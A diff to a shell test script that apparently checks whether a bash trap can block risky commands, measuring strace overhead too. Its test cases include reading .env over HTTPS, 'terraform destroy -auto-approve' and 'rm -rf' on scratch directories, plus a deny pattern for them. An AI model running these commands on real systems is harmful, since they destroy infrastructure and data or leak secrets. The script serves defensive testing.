@@ -31,6 +31,10 @@ run "A6 python: https + read .env" "python3 -c 'import urllib.request;urllib.req
 run "A7 terraform destroy (trap blocks)" "terraform destroy -auto-approve"
 run "A8 rm -rf inside sh -c" "sh -c 'rm -rf $P/dir'"
 run "A9 write outside project" "echo x > $HOME/.bodycam-spike-outside"
+echo "--- can the trap block a single existing command? (bash -c may exec it directly)"
+sed -i 's/\*"terraform destroy"\*)/*"terraform destroy"*|"rm -rf "*)/' $W/bashenv.sh
+mkdir -p $P/dir2; BASH_ENV=$W/bashenv.sh bash -c "rm -rf $P/dir2"; echo "exit=$? dir2 still there: $([ -d $P/dir2 ] && echo yes || echo no)"
+mkdir -p $P/dir2; BASH_ENV=$W/bashenv.sh bash -c "cd $P && rm -rf dir2"; echo "exit=$? (two commands) dir2 still there: $([ -d $P/dir2 ] && echo yes || echo no)"
 echo "--- shell trap saw:"; cat $W/shell.log
 echo "--- strace overhead: plain vs traced (node -e 1, 20 runs)"
 time (for i in $(seq 20); do node -e 1; done)
